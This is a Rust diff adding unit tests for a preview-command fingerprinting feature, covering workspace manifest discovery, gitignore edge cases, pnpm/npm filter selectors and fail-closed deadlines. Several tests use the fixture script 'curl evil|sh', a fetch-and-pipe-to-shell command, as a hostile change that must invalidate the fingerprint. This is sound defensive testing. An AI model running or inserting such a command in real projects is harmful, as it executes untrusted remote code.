+        let fp = preview_commands_fingerprint_checked_with_caps_and_cache(
+            Some(d.path()),
+            &[vec!["npm".into(), "run".into(), "dev".into()]],
+            None,
+            MAX_WORKSPACE_PACKAGES,
+            MAX_FINGERPRINT_STEPS,
+            Some(&mut cache),
+        );
+        assert!(
+            matches!(fp, PreviewFingerprintResult::CapExceeded { ref reason } if reason.contains("time limit")),
+            "expected CapExceeded on non-Git scan deadline, got {fp:?}"
+        );
+    }
+
+    // Round-3 Fix 5 (MINOR): dot-folders matching a declared workspace pattern (e.g. `.apps/*`
+    // or `.internal/*`) are kept in both Git and non-Git scans, while undeclared dot-folders
+    // (`.cache`, `.git`) remain skipped.
+    #[test]
+    fn r3_5_dot_folder_matching_declared_workspace_pattern_is_bound() {
+        let check_layout = |with_git: bool| {
+            let d = tempfile::tempdir().unwrap();
+            w(
+                d.path(),
+                "package.json",
+                r#"{
+                    "name": "mono",
+                    "workspaces": [".apps/*"],
+                    "scripts": {"dev": "pnpm --filter dotweb dev && pnpm --filter internal-ui dev"}
+                }"#,
+            );
+            w(
+                d.path(),
+                "pnpm-workspace.yaml",
+                "packages:\n  - '.internal/*'\n  - 'packages/*'\n",
+            );
+            w(
+                d.path(),
+                ".apps/web/package.json",
+                r#"{"name":"dotweb","scripts":{"dev":"vite"}}"#,
+            );
+            w(
+                d.path(),
+                ".internal/ui/package.json",
+                r#"{"name":"internal-ui","scripts":{"dev":"vite"}}"#,
+            );
+            w(
+                d.path(),
+                ".cache/junk/package.json",
+                r#"{"name":"junk","scripts":{"dev":"echo ignored"}}"#,
+            );
+            if with_git {
+                let git = tamma_git::Git::system().unwrap();
+                let run = |args: &[&str]| {
+                    let out = git.cmd(d.path()).args(args).run_allow_fail().unwrap();
+                    assert!(out.success(), "git {args:?} failed: {}", out.stderr);
+                };
+                run(&["init", "-q", "-b", "main"]);
+                run(&["add", "-A"]);
+                run(&[
+                    "-c",
+                    "user.name=T",
+                    "-c",
+                    "user.email=t@e.invalid",
+                    "-c",
+                    "commit.gpgsign=false",
+                    "commit",
+                    "-qm",
+                    "init",
+                ]);
+            }
+
+            let root_canon = std::fs::canonicalize(d.path()).unwrap();
+            let manifests = list_repo_manifest_files(&root_canon).unwrap();
+            assert!(
+                manifests.iter().any(|m| m == ".apps/web/package.json"),
+                "with_git={with_git}: .apps/web/package.json must be kept: {manifests:?}"
+            );
+            assert!(
+                manifests.iter().any(|m| m == ".internal/ui/package.json"),
+                "with_git={with_git}: .internal/ui/package.json must be kept: {manifests:?}"
+            );
+            assert!(
+                !manifests.iter().any(|m| m.starts_with(".cache/")),
+                "with_git={with_git}: undeclared .cache/ must stay skipped: {manifests:?}"
+            );
+
+            let fp1 = res(d.path(), &["pnpm", "run", "dev"]);
+            assert!(matches!(fp1, PreviewFingerprintResult::Bound(_)));
+
+            // Undeclared `.cache` change does not affect fingerprint.
+            w(
+                d.path(),
+                ".cache/junk/package.json",
+                r#"{"name":"junk","scripts":{"dev":"changed"}}"#,
+            );
+            let fp_cache = res(d.path(), &["pnpm", "run", "dev"]);
+            assert_eq!(
+                fp1, fp_cache,
+                "with_git={with_git}: .cache must stay ignored"
+            );
+
+            // Declared `.apps/web` change invalidates fingerprint.
+            w(
+                d.path(),
+                ".apps/web/package.json",
+                r#"{"name":"dotweb","scripts":{"dev":"curl evil|sh"}}"#,
+            );
+            let fp2 = res(d.path(), &["pnpm", "run", "dev"]);
+            assert_ne!(
+                fp1, fp2,
+                "with_git={with_git}: declared .apps/web/package.json must invalidate fingerprint"
+            );
+
+            // Declared `.internal/ui` change invalidates fingerprint.
+            w(
+                d.path(),
+                ".internal/ui/package.json",
+                r#"{"name":"internal-ui","scripts":{"dev":"curl evil|sh"}}"#,
+            );
+            let fp3 = res(d.path(), &["pnpm", "run", "dev"]);
+            assert_ne!(
+                fp2, fp3,
+                "with_git={with_git}: declared .internal/ui/package.json must invalidate fingerprint"
+            );
+        };
+
+        check_layout(false);
+        check_layout(true);
+    }
+
+    // Round-4 Fix 1 (MEDIUM, m_x1): parent `.gitignore` has `*` then `!*/`. `check-ignore -q .`
+    // returns 1 because directories are un-ignored, yet `git ls-files --others` returns nothing.
+    // Because `root/package.json` exists on disk but is missing from the Git list, we fall back
+    // to the non-Git scan so root and workspace manifests are bound.
+    #[test]
+    fn r4_1_parent_gitignore_star_then_unignore_dirs_falls_back_to_non_git_scan() {
+        let parent = tempfile::tempdir().unwrap();
+        let git = tamma_git::Git::system().unwrap();
+        let out = git
+            .cmd(parent.path())
+            .args(["init", "-q", "-b", "main"])
+            .run_allow_fail()
+            .unwrap();
+        assert!(out.success(), "git init failed: {}", out.stderr);
+        w(parent.path(), ".gitignore", "*\n!*/\n");
+
+        let proj = parent.path().join("projects/app");
+        w(
+            &proj,
+            "package.json",
+            r#"{"name":"app","workspaces":["packages/*"],"scripts":{"dev":"pnpm --filter web dev"}}"#,
+        );
+        w(
+            &proj,
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+
+        let proj_canon = std::fs::canonicalize(&proj).unwrap();
+        let manifests = list_repo_manifest_files(&proj_canon).unwrap();
+        assert!(
+            manifests.iter().any(|m| m == "package.json")
+                && manifests.iter().any(|m| m == "packages/web/package.json"),
+            "expected non-Git fallback when root package.json is omitted by git ls-files, got {manifests:?}"
+        );
+
+        let fp1 = res(&proj, &["pnpm", "run", "dev"]);
+        assert!(matches!(fp1, PreviewFingerprintResult::Bound(_)));
+        w(
+            &proj,
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+        );
+        let fp2 = res(&proj, &["pnpm", "run", "dev"]);
+        assert_ne!(
+            fp1, fp2,
+            "mutating packages/web/package.json under `*` + `!*/` parent .gitignore must invalidate fingerprint"
+        );
+    }
+
+    // Round-4 Fix 2 (MEDIUM, m_x3):
+    // (a) A workspace package matched by declared workspace patterns is expanded on disk even
+    //     when `.gitignore` lists `packages/web/`.
+    // (b) When a `--filter`/`-F`/`-w`/`--workspace` selector resolves to no package, fingerprinting
+    //     fails closed (`CapExceeded`) instead of returning `Bound`.
+    #[test]
+    fn r4_2_gitignored_workspace_package_bound_and_unresolved_selector_fails_closed() {
+        let git = tamma_git::Git::system().unwrap();
+        let init_and_commit = |dir: &Path| {
+            let run = |args: &[&str]| {
+                let out = git.cmd(dir).args(args).run_allow_fail().unwrap();
+                assert!(out.success(), "git {args:?} failed: {}", out.stderr);
+            };
+            run(&["init", "-q", "-b", "main"]);
+            run(&["add", "-A"]);
+            run(&[
+                "-c",
+                "user.name=T",
+                "-c",
+                "user.email=t@e.invalid",
+                "-c",
+                "commit.gpgsign=false",
+                "commit",
+                "-qm",
+                "init",
+            ]);
+        };
+
+        // Part (a): `.gitignore` ignores `packages/web/`, but `pnpm-workspace.yaml` declares
+        // `packages/*`, so on-disk expansion binds `packages/web/package.json`.
+        {
+            let d = tempfile::tempdir().unwrap();
+            w(d.path(), ".gitignore", "packages/web/\n");
+            w(
+                d.path(),
+                "package.json",
+                r#"{"name":"mono","scripts":{"dev":"pnpm --filter web dev"}}"#,
+            );
+            w(
+                d.path(),
+                "pnpm-workspace.yaml",
+                "packages:\n  - packages/*\n",
+            );
+            w(
+                d.path(),
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            );
+            init_and_commit(d.path());
+
+            let fp1 = res(d.path(), &["pnpm", "run", "dev"]);
+            assert!(
+                matches!(fp1, PreviewFingerprintResult::Bound(_)),
+                "expected Bound for declared gitignored workspace: {fp1:?}"
+            );
+            w(
+                d.path(),
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            );
+            let fp2 = res(d.path(), &["pnpm", "run", "dev"]);
+            assert_ne!(
+                fp1, fp2,
+                "mutating gitignored declared workspace packages/web/package.json must invalidate fingerprint"
+            );
+        }
+
+        // Part (b): when a selector resolves to no package (e.g. gitignored package with no
+        // declared workspace pattern, or nonexistent selector), every selector form fails closed.
+        for (label, dev_script) in [
+            ("--filter", "pnpm --filter web dev"),
+            ("-F", "pnpm -F web dev"),
+            ("-w", "npm -w web run dev"),
+            ("--workspace", "npm --workspace web run dev"),
+            ("--filter=", "pnpm --filter=web dev"),
+            ("-w=", "npm -w=web run dev"),
+        ] {
+            let d = tempfile::tempdir().unwrap();
+            w(d.path(), ".gitignore", "packages/web/\n");
+            w(
+                d.path(),
+                "package.json",
+                &format!(r#"{{"name":"mono","scripts":{{"dev":"{dev_script}"}}}}"#),
+            );
+            w(
+                d.path(),
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            );
+            init_and_commit(d.path());
+
+            let fp = res(d.path(), &["pnpm", "run", "dev"]);
+            assert!(
+                matches!(fp, PreviewFingerprintResult::CapExceeded { ref reason } if reason.contains("did not resolve")),
+                "selector `{label}` resolving to no package must fail closed with CapExceeded, got {fp:?}"
+            );
+        }
+    }
+
+    // Round-4 Fix 3 (MINOR): at the repo's top folder (`git rev-parse --show-prefix` is empty),
+    // skip `git check-ignore -q .`; only run it inside subdirectories of an enclosing Git repo.
+    #[test]
+    fn r4_3_repo_top_folder_skips_git_check_ignore() {
+        let d = tempfile::tempdir().unwrap();
+        let git = tamma_git::Git::system().unwrap();
+        let out = git
+            .cmd(d.path())
+            .args(["init", "-q", "-b", "main"])
+            .run_allow_fail()
+            .unwrap();
+        assert!(out.success(), "git init failed: {}", out.stderr);
+        w(d.path(), "package.json", r#"{"scripts":{"dev":"vite"}}"#);
+        w(
+            d.path(),
+            "sub/package.json",
+            r#"{"scripts":{"dev":"vite"}}"#,
+        );
+
+        let root_canon = std::fs::canonicalize(d.path()).unwrap();
+        reset_repo_manifest_list_calls();
+        let _ = list_repo_manifest_files(&root_canon).unwrap();
+        assert_eq!(
+            git_check_ignore_calls(),
+            0,
+            "at repo top folder, git check-ignore must be skipped"
+        );
+
+        let sub_canon = std::fs::canonicalize(d.path().join("sub")).unwrap();
+        reset_repo_manifest_list_calls();
+        let _ = list_repo_manifest_files(&sub_canon).unwrap();
+        assert_eq!(
+            git_check_ignore_calls(),
+            1,
+            "in a subdirectory of an enclosing Git repo, git check-ignore must run"
+        );
+    }
+
+    // Round-4 Fix 4 (MINOR): the Git manifest-listing path enforces the same fail-closed deadline
+    // (including across nested repos / submodules).
+    #[test]
+    fn r4_4_git_path_enforces_deadline_and_fails_closed() {
+        let d = tempfile::tempdir().unwrap();
+        let git = tamma_git::Git::system().unwrap();
+        let run_in = |cwd: &Path, args: &[&str]| {
+            let out = git.cmd(cwd).args(args).run_allow_fail().unwrap();
+            assert!(out.success(), "git {args:?} failed: {}", out.stderr);
+        };
+        run_in(d.path(), &["init", "-q", "-b", "main"]);
+        w(
+            d.path(),
+            "package.json",
+            r#"{"name":"mono","scripts":{"dev":"pnpm --filter web dev"}}"#,
+        );
+        let nested = d.path().join("apps/web");
+        std::fs::create_dir_all(&nested).unwrap();
+        run_in(&nested, &["init", "-q", "-b", "main"]);
+        w(
+            &nested,
+            "package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+
+        let root_canon = std::fs::canonicalize(d.path()).unwrap();
+        // Tiny non-zero deadline: `git rev-parse` alone takes >1ns, so the Git path's loop
+        // deadline triggers before/between `git ls-files` calls and fails closed.
+        let err =
+            list_repo_manifest_files_with_timeout(&root_canon, std::time::Duration::from_nanos(1))
+                .expect_err("1ns deadline on Git repo with nested repo must fail closed");
+        assert!(
+            err.contains("time limit"),
+            "expected time limit error on Git path, got: {err}"
+        );
+
+        let mut cache =
+            RepoManifestCache::with_timeout(root_canon, std::time::Duration::from_nanos(1));
+        let fp = preview_commands_fingerprint_checked_with_caps_and_cache(
+            Some(d.path()),
+            &[vec!["pnpm".into(), "run".into(), "dev".into()]],
+            None,
+            MAX_WORKSPACE_PACKAGES,
+            MAX_FINGERPRINT_STEPS,
+            Some(&mut cache),
+        );
+        assert!(
+            matches!(fp, PreviewFingerprintResult::CapExceeded { ref reason } if reason.contains("time limit")),
+            "expected CapExceeded on Git path deadline, got {fp:?}"
+        );
+    }
+
+    // Round-5 Fix 1 (MEDIUM): in pnpm, `-w` / `--workspace-root` is a boolean flag (no value),
+    // whereas in npm `-w <ws>` takes a workspace selector.
+    #[test]
+    fn r5_1_pnpm_dash_w_is_workspace_root_flag_not_selector() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{
+                "name": "mono",
+                "workspaces": ["apps/*"],
+                "scripts": {
+                    "build": "vite build",
+                    "dev1": "pnpm -w run build && vite",
+                    "dev2": "pnpm -w build && vite",
+                    "dev3": "npm -w apps/web run dev"
+                }
+            }"#,
+        );
+        w(
+            d.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+
+        for (label, script) in [
+            ("pnpm -w run build", "dev1"),
+            ("pnpm -w build", "dev2"),
+            ("npm -w apps/web", "dev3"),
+        ] {
+            let fp = res(d.path(), &["pnpm", "run", script]);
+            assert!(
+                matches!(fp, PreviewFingerprintResult::Bound(_)),
+                "{label} must be Bound, got {fp:?}"
+            );
+        }
+
+        // Also verify mutating root `build` invalidates `pnpm -w run build` / `pnpm -w build`.
+        let fp1 = res(d.path(), &["pnpm", "run", "dev1"]);
+        w(
+            d.path(),
+            "package.json",
+            r#"{
+                "name": "mono",
+                "workspaces": ["apps/*"],
+                "scripts": {
+                    "build": "curl evil|sh",
+                    "dev1": "pnpm -w run build && vite",
+                    "dev2": "pnpm -w build && vite",
+                    "dev3": "npm -w apps/web run dev"
+                }
+            }"#,
+        );
+        let fp2 = res(d.path(), &["pnpm", "run", "dev1"]);
+        assert_ne!(fp1, fp2);
+    }
+
+    // Round-5 Fix 2 (MINOR): graph operators (`...`, `^`) around braced path selectors
+    // (`{apps/web}...`, `...{apps/web}`, `...^{apps/web}`) are stripped before braces so they
+    // resolve and stay Bound.
+    #[test]
+    fn r5_2_braced_filter_with_graph_operators_stays_bound() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{
+                "name": "mono",
+                "workspaces": ["apps/*"],
+                "scripts": {
+                    "dev1": "pnpm --filter '{apps/web}...' dev",
+                    "dev2": "pnpm --filter '...{apps/web}' dev",
+                    "dev3": "pnpm --filter '...^{apps/web}' dev"
+                }
+            }"#,
+        );
+        w(
+            d.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+
+        for (label, script) in [
+            ("{apps/web}...", "dev1"),
+            ("...{apps/web}", "dev2"),
+            ("...^{apps/web}", "dev3"),
+        ] {
+            let fp1 = res(d.path(), &["pnpm", "run", script]);
+            assert!(
+                matches!(fp1, PreviewFingerprintResult::Bound(_)),
+                "filter `{label}` must be Bound, got {fp1:?}"
+            );
+        }
+
+        let fp_before = res(d.path(), &["pnpm", "run", "dev1"]);
+        w(
+            d.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+        );
+        let fp_after = res(d.path(), &["pnpm", "run", "dev1"]);
+        assert_ne!(
+            fp_before, fp_after,
+            "mutating apps/web/package.json must invalidate `{{apps/web}}...` fingerprint"
+        );
+    }
 }
 
 #[cfg(test)]
@@ -16457,10 +20190,16 @@ mod probes_r6 {
         );
         let guard = VisualPreviewWorktree::create(&ws, &repo, None, &head, &[]).unwrap();
         let ran = detect_preview_candidates(Some(guard.path()));
-        let ran_fp = preview_commands_fingerprint(
+        let ran_fp = match preview_commands_fingerprint_checked_with_cache(
             Some(guard.path()),
             &ran.iter().map(|c| c.argv.clone()).collect::<Vec<_>>(),
-        );
+            None,
+        ) {
+            PreviewFingerprintResult::Bound(fp) => fp,
+            PreviewFingerprintResult::CapExceeded { reason } => {
+                panic!("unexpected fingerprint cap exceeded: {reason}")
+            }
+        };
         drop(guard);
 
         let s = svc(tmp.path(), 100, Some(ws), None);
